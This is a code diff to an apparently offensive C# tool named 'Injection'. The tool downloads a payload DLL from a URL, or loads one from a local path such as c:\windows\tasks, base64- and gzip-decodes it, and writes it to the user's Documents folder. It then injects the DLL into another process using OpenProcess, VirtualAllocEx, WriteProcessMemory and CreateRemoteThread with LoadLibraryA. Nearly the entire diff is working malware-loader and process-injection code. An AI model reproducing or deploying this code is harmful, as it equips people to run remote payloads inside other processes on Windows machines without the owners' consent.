@@ -10,6 +10,8 @@ using System.Configuration.Assemblies;
 using System.Reflection;
 using DInvoke.Data;
 using DInvoke.ManualMap;
+using System.IO;
+using System.IO.Compression;
 
 namespace Injection
 {
@@ -53,39 +55,82 @@ namespace Injection
         const uint MEM_RESERVE = 0x2000;
         const uint PAGE_EXECUTE_READWRITE = 0x40;        
 
-        private byte [] getDllBytes()
+        private byte [] getDllName()
         {
-            byte[] dllBytes = null;
-            if (!string.IsNullOrEmpty(this.payloadName))
+            byte[] dllName = null;
+            if (!string.IsNullOrEmpty(this.payloadLoadPath))
             {
-                if (this.payloadName.Contains(":"))
+                // dllBytes will now contain either the direct path to the DLL or the downloaded DLL path
+                if (this.payloadLoadPath.Contains(":")) //direct path like c:\windows\tasks\payload.dll
                 {                    
-                    Console.WriteLine("Payload name contains a colon, which may indicate an absolute path: " + this.payloadName);
+                    Console.WriteLine("Payload name contains a colon, which may indicate an absolute path: " + this.payloadLoadPath);
                     Console.WriteLine("Loading the dll directly");
-                    dllBytes = Encoding.Default.GetBytes(this.payloadName + "\0");
+                    if (this.payloadLoadPath.EndsWith(".txt")) {
+                        byte [] fileBytes = File.ReadAllBytes(this.payloadLoadPath);
+                        byte [] dllBytes = decodeDllBytes(fileBytes);
+                        string newFilePath = Path.ChangeExtension(this.payloadLoadPath, null);
+                        File.WriteAllBytes(newFilePath, dllBytes);
+                        dllName = Encoding.Default.GetBytes(newFilePath + "\0");
+                    }
+                    else if (this.payloadLoadPath.EndsWith(".dll"))
+                    {
+                        dllName = Encoding.Default.GetBytes(this.payloadLoadPath + "\0");
+                    }
+                    else
+                    {
+                        Console.WriteLine("Unsupported payload file type: " + this.payloadLoadPath);
+                    }
+
                 }
-                else {
-                    Console.WriteLine("Downloading DLL to local path: " + this.payloadName);
-                    String dir = Environment.GetFolderPath(Environment.SpecialFolder.MyDocuments);
-                    String dllName = dir + "\\" + this.payloadName + ".dll";
-                    WebClient wc = new WebClient();
-                    wc.DownloadFile(this.downloadUrl, dllName);                
-                    dllBytes = Encoding.Default.GetBytes(dllName+ "\0");
-                }          
+                else { 
+                    // Download the DLL from the specified URL
+                    byte [] downloadedBytes = download().GetAwaiter().GetResult();
+                    byte [] dllBytes = decodeDllBytes(downloadedBytes);
+                    //given something like payload.dll, so try to download using the download url instead
+                    string payloadName = Path.GetFileName(this.payloadLoadPath);                    
+                    payloadName = Path.ChangeExtension(payloadName, ".dll");
+                    String dllNameString = Environment.GetFolderPath(Environment.SpecialFolder.MyDocuments) + "\\" + payloadName;
+                    if (dllBytes != null) {
+                        Console.WriteLine("Writing DLL bytes to local path: " + dllNameString);
+                        File.WriteAllBytes(dllNameString, dllBytes);
+                        dllName = Encoding.Default.GetBytes(dllNameString+ "\0");
+
+                    }
+                    else
+                    {
+                        Console.WriteLine("Failed to download DLL bytes from URL: " + this.downloadUrl);
+                    }
+                }  
             }
             else {
-                try
-                {
-                    Console.WriteLine("Downloading DLL from URL to memory: " + this.downloadUrl);
-                    dllBytes = download().GetAwaiter().GetResult();
-                }   
-                catch (Exception ex)
-                {
-                    Console.WriteLine("Error downloading file: " + ex.Message);
-                }
+                Console.WriteLine("Current does nothig");
             }
-            return dllBytes;
+            return dllName;
         }
+
+        private byte[] decodeDllBytes(byte [] data)
+        {
+            if (this.downloadUrl.EndsWith(".txt")) {
+                Console.WriteLine("Decoding DLL bytes from base64 and decompressing.");
+                String base64String = System.Text.Encoding.UTF8.GetString(data);
+                byte [] decodedBytes = Convert.FromBase64String(base64String);
+                System.IO.Compression.GZipStream gzip = new System.IO.Compression.GZipStream(new MemoryStream(decodedBytes), System.IO.Compression.CompressionMode.Decompress);
+                using (MemoryStream ms = new MemoryStream())
+                {
+                    gzip.CopyTo(ms);
+                    this.dllBytes = ms.ToArray();
+                }
+                Console.WriteLine("Decoded and decompressed DLL bytes.");
+            }
+            else
+            {
+                this.dllBytes = data;
+            }
+            return this.dllBytes;
+
+        }
+        private byte[] dllName;
+        private byte[] dllBytes;
         public override void run()
         {
 
@@ -117,37 +162,46 @@ namespace Injection
             {
                 return;
             }
-            byte [] dllBytes = getDllBytes();
 
-            if (dllBytes == null) 
-            {
-                Console.WriteLine("Error: DLL bytes are null.");
-                return;
-            }
             IntPtr hProcess = OpenProcess(0x001F0FFF, false, pid);
-            IntPtr addr = VirtualAllocEx(hProcess, IntPtr.Zero, (uint)dllBytes.Length, 0x3000, 0x40);
+            IntPtr addr = IntPtr.Zero;
             IntPtr outSize;
-            Boolean res = WriteProcessMemory(hProcess, addr, dllBytes, dllBytes.Length, out outSize);
-            if (!res)
+            this.dllName = getDllName();
+            if (this.dllName == null) 
             {
-                Console.WriteLine("Error: Failed to write DLL to process memory.");
-                Console.WriteLine("DLL bytes length: " + (dllBytes != null ? dllBytes.Length.ToString() : "null"));
-                int errorCode = Marshal.GetLastWin32Error();
-                Console.WriteLine($"WriteProcessMemory failed. Windows Error Code: {errorCode}");
+                Console.WriteLine("Error: DLL name is null.");
                 return;
             }
-            if (!string.IsNullOrEmpty(this.payloadName))
+            IntPtr hThread = IntPtr.Zero;
+            if (!string.IsNullOrEmpty(this.payloadLoadPath))            
             {
-                Console.WriteLine("Using LoadLibraryA to inject DLL.");
+                addr = VirtualAllocEx(hProcess, IntPtr.Zero, 0x1000, 0x3000, 0x40);
+                Console.WriteLine("Using LoadLibraryA to inject DLL with name: " + System.Text.Encoding.ASCII.GetString(this.dllName));
+                Boolean res = WriteProcessMemory(hProcess, addr, this.dllName, this.dllName.Length, out outSize);
+                if (!checkWriteProcessMemeoryResult(res))
+                {
+                    return;
+                }
                 IntPtr loadLib = GetProcAddress(GetModuleHandle("kernel32.dll"), "LoadLibraryA");
-                IntPtr hThread = CreateRemoteThread(hProcess, IntPtr.Zero, 0, loadLib, addr, 0, IntPtr.Zero);
+                hThread = CreateRemoteThread(hProcess, IntPtr.Zero, 0, loadLib, addr, 0, IntPtr.Zero);
             }
             else
             {
-                Console.WriteLine("Using direct memory execution to inject DLL.");
-                CreateRemoteThread(hProcess, IntPtr.Zero, 0, addr, IntPtr.Zero, 0, IntPtr.Zero);
+                Console.WriteLine("Currently not implemented.");
             }
+        }
 
+        bool checkWriteProcessMemeoryResult(Boolean res)
+        {
+            if (!res)
+            {
+                Console.WriteLine("Error: Failed to write DLL to process memory.");
+                Console.WriteLine("DLL bytes length: " + (this.dllBytes != null ? this.dllBytes.Length.ToString() : "null"));
+                int errorCode = Marshal.GetLastWin32Error();
+                Console.WriteLine($"WriteProcessMemory failed. Windows Error Code: {errorCode}");
+                return false;
+            }
+            return true;
         }
     }
 }
